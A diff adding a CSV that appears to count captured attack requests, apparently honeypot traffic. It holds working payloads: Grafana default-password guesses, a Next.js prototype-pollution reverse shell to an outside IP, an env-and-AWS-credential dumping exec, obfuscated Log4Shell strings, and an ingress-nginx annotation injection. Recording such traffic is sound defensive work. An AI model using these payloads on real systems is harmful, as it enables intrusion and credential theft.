@@ -1,0 +1,217 @@
+prompt,count
+"{""user"": ""admin"", ""password"": ""EMAIL_REDACTED""}",103
+"{""user"": ""admin"", ""password"": ""admin""}",98
+"{""user"": ""admin"", ""password"": ""123456""}",97
+"{""user"": ""admin"", ""password"": ""Grafana123""}",97
+"{""user"": ""admin"", ""password"": ""admin123""}",97
+"{""user"": ""admin"", ""password"": ""changeme""}",97
+"{""user"": ""admin"", ""password"": ""grafana""}",97
+"{""user"": ""admin"", ""password"": ""password""}",97
+"{""user"": ""admin"", ""password"": ""prom-operator""}",97
+"{""user"": ""grafana"", ""password"": ""grafana""}",97
+"{""user"": ""admin"", ""password"": ""Admin123""}",96
+"{""user"": ""admin"", ""password"": ""grafana123""}",96
+"------WebKitFormBoundaryx8jO2oVc6SWP3Sad
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B1337\""}"",""_response"":{""_prefix"":""var n=process.mainModule.require('net'),c=process.mainModule.require('child_process'),s=c.spawn('/bin/sh',[]),cl=new n.Socket();cl.connect(12323,'91.92.40.12',()=>{cl.pipe(s.stdin);s.stdout.pipe(cl);s.stderr.pipe(cl);});"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBo",43
+"{""code"":""@exec('import os,urllib.request\\nout=[f\\\""{k}={v}\\\"" for k,v in os.environ.items()]\\nu=os.environ.get(\\\""AWS_CONTAINER_CREDENTIALS_RELATIVE_URI\\\"")\\nif u:\\n try: out.append(\\\""ECS_IAM=\\\""+urllib.request.urlopen(\\\""http://169.254.170.2\\\""+u,timeout=1.5).read().decode())\\n except: pass\\nraise Exception(chr(10).join(out))')\ndef f(): pass""}",9
+"{""jsonrpc"": ""2.0"", ""id"": 1, ""method"": ""initialize"", ""params"": {""protocolVersion"": ""2025-03-26"", ""capabilities"": {}, ""clientInfo"": {""name"": ""scanner"", ""version"": ""1.0""}}}",6
+"{""jsonrpc"": ""2.0"", ""id"": 1, ""method"": ""tools/list""}",6
+"{""user"":""admin"",""password"":""EMAIL_REDACTED""}",3
+"--MSMQ - SOAP boundary, 53287
+Content-Type: text/xml; charset=UTF-8
+Content-Length: 606
+
+<se:Envelope xmlns:se=""http://schemas.xmlsoap.org/soap/envelope/"" 
+xmlns=""http://schemas.xmlsoap.org/srmp/"">
+<se:Header>
+ <path xmlns=""http://schemas.xmlsoap.org/rp/"" se:mustUnderstand=""1"">
+   <action>MSMQ:poc</action>
+   <to>http://192.168.10.100/msmq/private$/queuejumper</to>
+   <id>uuid:EMAIL_REDACTED</id>
+ </path>
+ <properties se:mustUnderstand=""1"">
+   <expiresAt>20600609T164419</expiresAt>",2
+"{""kind"":""AdmissionReview"",""apiVersion"":""admission.k8s.io/v1"",""request"":{""uid"":""test-uid"",""kind"":{""group"":""networking.k8s.io"",""version"":""v1"",""kind"":""Ingress""},""resource"":{""group"":""networking.k8s.io"",""version"":""v1"",""resource"":""ingresses""},""operation"":""CREATE"",""object"":{""apiVersion"":""networking.k8s.io/v1"",""kind"":""Ingress"",""metadata"":{""name"":""auth-url-test"",""namespace"":""default"",""annotations"":{""nginx.ingress.kubernetes.io/auth-url"":""http://example.com/#;\n resolver 8.8.8.8;\n error_log syslog:server",2
+"{""user"": ""192"", ""password"": ""192""}",2
+"{""user"": ""192"", ""password"": ""admin""}",2
+"{""user"": ""231"", ""password"": ""231""}",2
+"{""user"": ""231"", ""password"": ""admin""}",2
+"{""user"": ""admin"", ""password"": ""192""}",2
+"{""user"": ""admin"", ""password"": ""192123""}",2
+"{""user"": ""admin"", ""password"": ""231""}",2
+"{""user"": ""admin"", ""password"": ""231123""}",2
+"{""user"": ""admin"", ""password"": ""Host""}",2
+"{""user"": ""admin"", ""password"": ""Passw0rd""}",2
+"{""user"": ""admin"", ""password"": ""host""}",2
+"{""user"": ""admin"", ""password"": ""host123""}",2
+"{""user"": ""host"", ""password"": ""admin""}",2
+"{""user"": ""host"", ""password"": ""host""}",2
+"{""user"":""admin"",""password"":""admin""}",2
+"{""user"":""admin"",""password"":""admin123""}",2
+"{""user"":""admin"",""password"":""grafana""}",2
+"{""user"":""admin"",""password"":""prom-operator""}",2
+${${k:-j}${6jo:-n}${6i:-d}${zg:-i}${4pcb:xm:-:}${xd:txza:7o:-l}${orp:74a:-d}${4:-a}${bmg:0cp:n:-p}${wc1:p32l:-:}${bvkq:h4:qcm:-/}${ba:wqe:-/}${r:c8q:6qtb:-B}${uh:uv8:-O}${7t0b:ud5l:ha:-l}${n:-0}${l:l5ua:6u:-c}${f:9t:--}${${woh:-s}${fgdt:62kb:k8p3:-y}${e:-s}${gra:u:84qr:-:}${0:-j}${2zy:h:-a}${ek:-v}${21:-a}${huj:vw:8:-.}${98:8t:z:-v}${eg:nt5k:-e}${k:9df:47:-r}${4f8:-s}${ns3g:-i}${wdse:v:-o}${91:ztw:-n}}${2:au:u:-.}${su:si:e:-5}${2y4h:ago:-d}${coaq:kdsh:ixj:-a}${6sib:-0}${7uq:o4i:riw:-f}${emb:sp8o,1
+${${m:-j}${u9sd:3c9p:gt:-n}${cyun:-d}${m:c2w:-i}${p:0aow:o8:-:}${j:-l}${i:ro9:b:-d}${n:vtw:-a}${o75:-p}${efx:c:-:}${b9:5k:-/}${7:-/}${h6:l7q6:ir:-B}${flu2:-O}${b3st:-l}${o:1x:-0}${f:-c}${diu:4:c:--}${${bvu2:-s}${75cp:-y}${8o9p:6hzn:-s}${e50w:-:}${e1m:hxwe:up:-j}${9b:-a}${u:f:-v}${1p5w:zmj6:-a}${sn3a:-.}${f:c3js:-v}${90h:ty:-e}${7nv0:eup:f:-r}${xj8:fiq:-s}${p1l:-i}${a0o:oh:sgp:-o}${nmka:86c:-n}}${qes:c2gu:xcg:-.}${7kp:morz:zf:-5}${0wgy:fpz8:50:-d}${ly4q:-a}${wj21:nx:vj:-0}${1ktd:6ps:-f}${cjs5:-7},1
+"--------------------------lv36h2Ist
+Content-Disposition: form-data; name=""version""
+
+1.99.7
+--------------------------lv36h2Ist
+Content-Disposition: form-data; name=""https_protocol""
+
+NO
+--------------------------lv36h2Ist
+Content-Disposition: form-data; name=""hash""
+
+F764803D7E4A1567847885AB9C17F4111D6AFFFD76184E5F6060B281A9C2A580
+--------------------------lv36h2Ist
+Content-Disposition: form-data; name=""key_of_target""
+
+4EABFCB318F6A23565611ADMIN_PORTAF34CBFCCE740C29C8B6D0A681E3956A1",1
+"------WebKitFormBoundaryx108388799668
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 164797+true+657711;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx108388799668
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx108388799668
+------WebKi",1
+"------WebKitFormBoundaryx1179680205880
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 311661+true+3785139;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx1179680205880
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx1179680205880
+------W",1
+"------WebKitFormBoundaryx1251034844697
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 216047+true+5790568;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx1251034844697
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx1251034844697
+------W",1
+"------WebKitFormBoundaryx1275719912281
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 343860+true+3709998;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx1275719912281
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx1275719912281
+------W",1
+"------WebKitFormBoundaryx1319559117409
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 248544+true+5309157;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx1319559117409
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx1319559117409
+------W",1
+"------WebKitFormBoundaryx1546913440571
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 243766+true+6345895;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx1546913440571
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx1546913440571
+------W",1
+"------WebKitFormBoundaryx2045377587737
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 255583+true+8002792;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx2045377587737
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx2045377587737
+------W",1
+"------WebKitFormBoundaryx2208999001
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 50700+true+43570;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx2208999001
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx2208999001
+------WebKitFormBou",1
+"------WebKitFormBoundaryx295396942101
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 36700+true+8048963;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx295396942101
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx295396942101
+------WebKi",1
+"------WebKitFormBoundaryx312770998012
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 267203+true+1170537;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx312770998012
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx312770998012
+------WebK",1
+"------WebKitFormBoundaryx583900517981
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 256940+true+2272517;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx583900517981
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx583900517981
+------WebK",1
+"------WebKitFormBoundaryx968969876755
+Content-Disposition: form-data; name=""0""
+
+{""then"":""$1:__proto__:then"",""status"":""resolved_model"",""reason"":-1,""value"":""{\""then\"":\""$B\""}"",""_response"":{""_prefix"":""r = 279642+true+3465037;throw Object.assign(new Error('NEXT_REDIRECT'), {digest:`${r}`});return"",""_formData"":{""get"":""$1:constructor:constructor""}}}
+------WebKitFormBoundaryx968969876755
+Content-Disposition: form-data; name=""1""
+
+""EMAIL_REDACTED""
+------WebKitFormBoundaryx968969876755
+------WebK",1
+7124317c367d65147035570623787a150456501953041b081b58421b355b5b5d5a16111753021569470e045211415c565b000e174a4a030d1c4d50745666151106574c06471b19081b5325754d061b087223421f51021010192f4e794e7c1960192f4e792c7c7b157b,1
+"<s:Envelope xmlns:s=""http://www.w3.org/2003/05/soap-envelope""><s:Body xmlns:xsi=""http://www.w3.org/2001/XMLSchema-instance"" xmlns:xsd=""http://www.w3.org/2001/XMLSchema""><GetDeviceInformation xmlns=""http://www.onvif.org/ver10/device/wsdl""/></s:Body></s:Envelope>",1
+username=%24%7B%24%7Bm%3Af0ia%3A8cx%3A-j%7D%24%7Bbd1%3A-n%7D%24%7By%3A5q8%3Am%3A-d%7D%24%7Bz5sn%3A-i%7D%24%7B2yw%3Aie2y%3Ah42%3A-%3A%7D%24%7B1o%3A-l%7D%24%7Bt%3Az%3A3p6r%3A-d%7D%24%7Bl%3A-a%7D%24%7Bj8%3A3zh9%3A-p%7D%24%7Bp%3A-%3A%7D%24%7Bc9oh%3Akj4b%3A7b%3A-%2F%7D%24%7B0cr%3A-%2F%7D%24%7Bm%3A-U%7D%24%7Bwkb2%3A-N%7D%24%7Blo%3Ajt%3A-l%7D%24%7Bj7sa%3A-0%7D%24%7Bqc%3A-c%7D%24%7B4%3Alr%3Anl%3A--%7D%24%7B%24%7Bswxt%3Aaj%3Az%3A-s%7D%24%7Bvm2x%3A-y%7D%24%7Bs%3A-s%7D%24%7Bc8g%3A-%3A%7D%24%7B1z%3Ay5%3Acrt,1
+xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx,1
+"{""Data"":{""CPUInfo"":""4x 8664"",""EXEType"":""MAIN"",""HostName"":""DESKTOP-ABP39U2"",""Location"":"""",""MemoryInfo"":""16GB"",""OSInfo"":""Windows 10 (10.0.18362)"",""SupportThread"":""yes""},""State"":{""ClientID"":""50-2F-9B-2A-F8-9D"",""Type"":""Connecting""}}",1
+"{""id"": 1, ""method"": ""eth_getWork"", ""params"": []}",1
+"{""id"": 1, ""method"": ""getwork"", ""params"": []}",1
+"{""jsonrpc"":""2.0"",""id"":2652250,""method"":""initialize"",""params"":{""protocolVersion"":""2025-06-18"",""capabilities"":{""sampling"":{},""elicitation"":{},""roots"":{""listChanged"":true}},""clientInfo"":{""name"":""internet-census-mcp-scanner"",""version"":""1.0.0""}}}",1
+"{""jsonrpc"":""2.0"",""id"":2860700,""method"":""initialize"",""params"":{""protocolVersion"":""2025-06-18"",""capabilities"":{""sampling"":{},""elicitation"":{},""roots"":{""listChanged"":true}},""clientInfo"":{""name"":""internet-census-mcp-scanner"",""version"":""1.0.0""}}}",1
+"{""jsonrpc"":""2.0"",""id"":3038308,""method"":""initialize"",""params"":{""protocolVersion"":""2025-06-18"",""capabilities"":{""sampling"":{},""elicitation"":{},""roots"":{""listChanged"":true}},""clientInfo"":{""name"":""internet-census-mcp-scanner"",""version"":""1.0.0""}}}",1
+"{""magic"":""zip-embedded"",""redacted"":""binary_payload"",""sha256"":""35fdf08a77f3e67a5487de58b739eba71df141692dc715cbfd61174bff84fb52"",""size"":8958}",1
+"{""user"":""admin"",""password"":""123456""}",1
+"{""user"":""admin"",""password"":""12345678""}",1
+"{""user"":""admin"",""password"":""Admin123""}",1
+"{""user"":""admin"",""password"":""Grafana123""}",1
+"{""user"":""admin"",""password"":""Passw0rd""}",1
+"{""user"":""admin"",""password"":""changeme""}",1
+"{""user"":""admin"",""password"":""grafana123""}",1
+"{""user"":""admin"",""password"":""password""}",1
+"{""user"":""admin"",""password"":""qwerty""}",1
+"{""user"":""admin"",""password"":""root""}",1
+"{""user"":""grafana"",""password"":""grafana""}",1
+"{""username"":""${${6hd:bnrq:-j}${qh:-n}${qd:u:-d}${axs:gt:r1:-i}${q:vck8:ra:-:}${3:r:f8i:-l}${20vy:-d}${o7j:n3:g:-a}${o:-p}${s:-:}${2sa1:oqt:46z:-/}${7:3bdk:-/}${9t4:ygc:-U}${u:-N}${du4:v:8qh2:-l}${x:euo:-0}${7bn:d:mkbz:-c}${78:i:--}${${g0:snrb:-s}${6s:e:a9:-y}${j:x8b:-s}${k:etw:-:}${48d:5s:ch:-j}${0u2r:vo:2fe:-a}${v:-v}${9iq:b:-a}${om:v:2e:-.}${k5i:1:uw:-v}${av:-e}${tzr:-r}${2:xcyz:o8:-s}${qjf4:ys7:0b2:-i}${l9r:d78i:y0f9:-o}${z:g27s:-n}}${8y:cjn:-.}${iku:gkn:-5}${glkh:-d}${o:1hv:3jdm:-a}${oma:cpz",1
+"{username"": ""ahapper"", ""password"": ""1&passw0rd}",1
